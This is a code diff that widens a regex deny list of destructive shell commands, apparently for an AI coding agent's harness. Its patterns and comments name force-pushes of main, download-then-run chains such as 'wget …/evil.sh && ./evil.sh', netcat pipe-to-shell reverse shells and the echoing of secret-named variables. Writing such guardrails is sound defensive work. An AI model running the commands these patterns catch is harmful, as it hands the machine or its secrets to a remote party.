@@ -272,7 +272,14 @@ DESTRUCTIVE_BASH_PATTERNS: list[tuple[str, re.Pattern, str]] = [
             # twin; deleting a feature branch stays ask-tier.
             r"|(?:--delete|-d)\s+(?:refs/heads/)?"
             r"(?:main|master)(?![\w/-])"
-            r"|\s:(?:refs/heads/)?(?:main|master)(?![\w/-]))"),
+            r"|\s:(?:refs/heads/)?(?:main|master)(?![\w/-])"
+            # FIX43-B: "--delete origin main" (remote named
+            # first) was only ask-tier, and "--mirror"
+            # overwrites every remote ref including the
+            # default. Deleting a feature branch stays ask.
+            r"|(?:--delete|-d)\s+\S+\s+(?:refs/heads/)?"
+            r"(?:main|master)(?![\w/-])"
+            r"|--mirror\b)"),
         "Force-pushing the default branch rewrites shared history. "
         "Push to a feature branch, or force-push by hand after review.",
     ),
@@ -356,7 +363,20 @@ DESTRUCTIVE_BASH_PATTERNS: list[tuple[str, re.Pattern, str]] = [
             r"(?:/bin/)?(?:sh|bash|zsh|dash)\b"
             r"|\b(?:curl|wget)\b[^;&]*?(?:-o|-O|--output)"
             r"\s+(\S+)[^;&]*?(?:&&|;)\s*(?:sudo\s+)?"
-            r"(?:sh|bash|zsh)\s+\1(?:\s|;|&|$)"),
+            r"(?:sh|bash|zsh)\s+\1(?:\s|;|&|$)"
+            # FIX43-B: download-then-run spelled with the
+            # default saved name ("wget …/evil.sh && chmod +x
+            # evil.sh && ./evil.sh", "curl -O …/evil.sh &&
+            # ./evil.sh") or a ./file run of an -o/-O target
+            # was allow-tier. Downloading alone stays allowed.
+            r"|\b(?:curl|wget)\b[^;]*?/([\w.-]+\.(?:sh|bash|"
+            r"zsh|py|pl|rb))\b[^;]*?(?:&&|;)\s*(?:sudo\s+)?"
+            r"(?:(?:sh|bash|zsh|python3?|perl|ruby)\s+)?"
+            r"(?:\./)?\2(?:\s|;|&|$)"
+            r"|\b(?:curl|wget)\b[^;&]*?(?:-o|--output[= ]|-O)"
+            r"\s*(\S+)[^;]*?(?:&&|;)\s*(?:sudo\s+)?"
+            r"(?:(?:sh|bash|zsh|python3?)\s+)?(?:\./)?\3"
+            r"(?:\s|;|&|$)"),
         "Piping a download into a shell runs unreviewed remote "
         "code. Download it to a file, read it, then run it.",
     ),
@@ -465,7 +485,11 @@ DESTRUCTIVE_BASH_PATTERNS: list[tuple[str, re.Pattern, str]] = [
             # SYSTEM: are the -e/EXEC: twins.
             r"|\b(?:nc|ncat|netcat)\b[^;&|]*"
             r"\s--(?:sh-)?exec\b"
-            r"|\bsocat\b[^;&|]*\b(?:EXEC|SYSTEM):"),
+            r"|\bsocat\b[^;&|]*\b(?:EXEC|SYSTEM):"
+            # FIX43-B: "nc host 4444 | bash" is the telnet
+            # pipe-to-shell twin with no -e flag.
+            r"|\b(?:nc|ncat|netcat)\b[^;&]*\|\s*(?:sudo\s+)?"
+            r"(?:/bin/)?(?:sh|bash|zsh|dash)\b"),
         "Opening a reverse shell hands this computer to a "
         "remote listener. It is never an agent action.",
     ),
@@ -532,7 +556,18 @@ DESTRUCTIVE_BASH_PATTERNS: list[tuple[str, re.Pattern, str]] = [
             r"|\bprintenv\s+[A-Za-z0-9_]*(?:SECRET|TOKEN|"
             r"PASSWORD|PASSWD|API_?KEY|PRIVATE_?KEY)[A-Za-z0-9_]*\b"
             r"|\b(?:curl|wget)\b[^;&|]*@(?:~|\$\{?HOME\}?|"
-            r"/home/[^/\s'\"]+)/\.(?:ssh|aws|gnupg)/"),
+            r"/home/[^/\s'\"]+)/\.(?:ssh|aws|gnupg)/"
+            # FIX43-B: echo/printf of a secret-named variable
+            # and env/printenv/set filtered for secret names
+            # are the printenv-SECRET twin. Ordinary
+            # "echo $HOME" / "printenv HOME" stay allowed.
+            r"|\b(?:echo|printf)\b[^;&|]*\$\{?[A-Za-z0-9_]*"
+            r"(?i:SECRET|TOKEN|PASSWORD|PASSWD|API_?KEY|"
+            r"PRIVATE_?KEY|CREDENTIAL)[A-Za-z0-9_]*\}?"
+            r"|\b(?:env|printenv|set|export\s+-p)\b[^;&]*\|"
+            r"\s*(?:grep|egrep|rg)\b[^;&|]*"
+            r"(?i:SECRET|TOKEN|PASSWORD|PASSWD|API_?KEY|"
+            r"PRIVATE|CREDENTIAL)"),
         "Fetching or uploading a secret would hand it to the "
         "model, the transcript or a remote host. It is never "
         "an agent action.",
